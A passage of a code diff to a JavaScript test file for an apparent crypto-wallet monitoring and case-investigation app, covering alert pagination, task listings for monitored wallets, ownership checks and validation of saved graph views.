-    assert.equal(new Set(ordered.map(row => row.id)).size, 31);
-    assert.deepEqual(new Set(ordered.map(row => row.status)), new Set(['new', 'in_progress', 'closed']));
-    const last = first.alerts.at(-1);
-    const cursor = new URLSearchParams({ before: last.created_at, beforeId: last.id });
-    events.push({ ...original, id: crypto.randomUUID(), created_at: '2099-01-01T00:00:00Z' });
-    const next = await (await app.alerts.GET(request(query + '&' + cursor))).json();
-    assert.deepEqual(next, second);
-    assert.equal((await app.alerts.GET(request(query + '&beforeId=' + last.id))).status, 400);
-    assert.equal((await app.alerts.GET(request(query + '&page=1&' + cursor))).status, 400);
-    assert.equal((await app.alerts.GET(request(query + '&before=bad&beforeId=' + last.id))).status, 400);
-    assert.deepEqual((await (await app.alerts.GET(request(query, 'bob'))).json()).alerts, []);
-    assert.equal((await app.alerts.GET(request(query, null))).status, 401);
-  }
-
-  assert.equal(cases.versions.length, 2);
-});
-
 test('wallet monitoring enforces limit, ownership, validation and archives without deleting related rows', async () => {
   const tracked = [
     { id, owner_id: 'alice', chain: 'tron', address: tron, active: true, current_report_id: checkId, next_check_at: stamp },
     { id: checkId, owner_id: 'alice', chain: 'bitcoin', address: btc, active: false, current_report_id: id, next_check_at: stamp },
     ...Array.from({ length: 4 }, (_, index) => ({ id: String(index), owner_id: 'alice', address: `other-${index}`, active: true, next_check_at: stamp })),
   ];
-  const history = { alerts: [{ monitor_id: id, status: 'closed', case_id: checkId }], cases: [{ id: checkId }], reports: [{ id: checkId, chain: 'tron' }] };
+  const task = (owner, origin, state, created) => ({ id: crypto.randomUUID(), owner_id: owner, kind: 'triage', source: 'monitor', origin_ref: origin,
+    state, signal_count: 2, created_at: created, updated_at: created });
+  // Tasks of the radar signals in «Входящие» (ADR-047): an address shows its newest open task; a done one and another owner's stay out.
+  const tasks = [task('alice', 'wallet:tron:' + tron, 'done', '2026-11-27T00:00:00Z'), task('alice', 'wallet:tron:' + tron, 'in_work', '2026-11-28T00:00:00Z'),
+    task('alice', 'wallet:tron:' + tron, 'open', '2026-11-26T00:00:00Z'), task('bob', 'wallet:btc:' + btc, 'open', stamp), task('alice', 'wallet:btc:' + btc, 'done', stamp)];
+  const history = { tasks, cases: [{ id: checkId }], reports: [{ id: checkId, chain: 'tron' }] };
   const before = structuredClone(history);
   const limitError = { message: 'Maximum 5 active monitors per user' };
   const db = { storageClient: () => ({
     from(table) {
-      // Signal counts of the radar list (ADR-047): this fixture has no events.
-      if (table === 'wallet_monitor_events') return { select() { return this; }, eq() { return this; }, in() { return this; },
-        not() { return this; }, order() { return this; }, async range() { return { data: [] }; } };
+      if (table === 'core_tasks') {
+        let rows = tasks.slice();
+        return { select(columns) { assert.equal(columns, 'id,origin_ref,state,signal_count,updated_at'); this.columns = columns.split(','); return this; },
+          eq(key, value) { rows = rows.filter(row => row[key] === value); return this; },
+          neq(key, value) { rows = rows.filter(row => row[key] !== value); return this; },
+          in(key, values) { rows = rows.filter(row => values.includes(row[key])); return this; },
+          async order(key, { ascending }) {
+            rows.sort((a, b) => (a[key] < b[key] ? -1 : 1) * (ascending ? 1 : -1));
+            return { data: rows.map(row => Object.fromEntries(this.columns.map(column => [column, row[column]]))) };
+          } };
+      }
       assert.equal(table, 'wallet_monitors');
       let rows = tracked.slice();
       let patch;
@@ -2099,6 +2201,8 @@ test('wallet monitoring enforces limit, ownership, validation and archives witho
   assert.deepEqual(await (await status(tron,'alice')).json(),{monitor:{id,active:true}});
   assert.deepEqual(await (await status(btc,'alice')).json(),{monitor:{id:checkId,active:false}});
   assert.equal((await status('not-a-wallet','alice')).status,400);
+  const listed = (await (await app.monitoring.GET(request())).json()).wallets;
+  assert.deepEqual(listed.map(row => row.task), [{ id: tasks[1].id, state: 'in_work', signal_count: 2, updated_at: tasks[1].updated_at }, null, null, null, null, null]);
   const act = (body, owner) => app.monitoring.POST(request(body, owner));
   assert.equal((await act({ action: 'rename', id, label: ' чужое ' }, 'bob')).status, 404);
   assert.equal((await act({ action: 'archive', id }, 'bob')).status, 404);
@@ -2666,13 +2770,14 @@ test('remembered views are validated and versioned while dossier evidence and le
   assert.equal((await create({...firstView, hiddenConnections:['invalid']})).status,400);
   assert.equal((await create(firstView)).status, 201);
   const secondView = captureCaseGraphView({ center: { x: 245, y: -15 }, zoom: camera.zoom },
-    'out', false, filter, new Set([`a:${btc}`]), undefined, true, { names:'full', scores:false, networks:false, activity:false, monitoring:false, categoryIcons:false, amounts:'show' }, new Set([key]));
+    'out', false, filter, new Set([`a:${btc}`]), undefined, true, { names:'full', scores:false, networks:false, activity:false, categoryIcons:false, amounts:'show' }, new Set([key]));
   // An explicit full graph is distinct from the ranked view in older versions.
   secondView.flowPreview = false;
   assert.equal(caseGraphViewsEqual(firstView, { ...firstView, flowPreview: false }), false);
   assert.equal(caseGraphViewsEqual({ ...firstView, flowPreview: true }, { ...firstView, flowPreview: false }), false);
   assert.deepEqual(secondView.hiddenConnections, [key]);
-  assert.deepEqual(secondView.labels, {names:'full', scores:false, networks:false, activity:false, monitoring:false, categoryIcons:false, amounts:'show'});
+  assert.deepEqual(secondView.labels, {names:'full', scores:false, networks:false, activity:false, categoryIcons:false, amounts:'show'});
+
   assert.equal(secondView.individualTransfers, true);
   assert.equal(firstView.individualTransfers, undefined);
   const edit = (version, view, owner) => send(app.detail.PUT, { method: 'PUT', owner, body: { ...base, baseVersion: version, graphView: view } });
@@ -2694,6 +2799,9 @@ test('remembered views are validated and versioned while dossier evidence and le
   const merge = app.draftMerge.mergeCaseDraft(old.document, local, saved, { graphView: 'local' });
   assert.equal(merge.conflicts[0].field, 'graphView');
   assert.equal(merge.document.graphView, null);
+  // A view of an older version may still say to hide the alert badges, which C2 removed: it saves without that key.
+  assert.equal((await edit(4, { ...firstView, labels: { ...app.graphView.defaultGraphLabels, monitoring: false } })).status, 200);
+  assert.deepEqual((await (await send(app.detail.GET)).json()).document.graphView.labels, app.graphView.defaultGraphLabels);
   assert.deepEqual(historyCalls, []);
 });
 
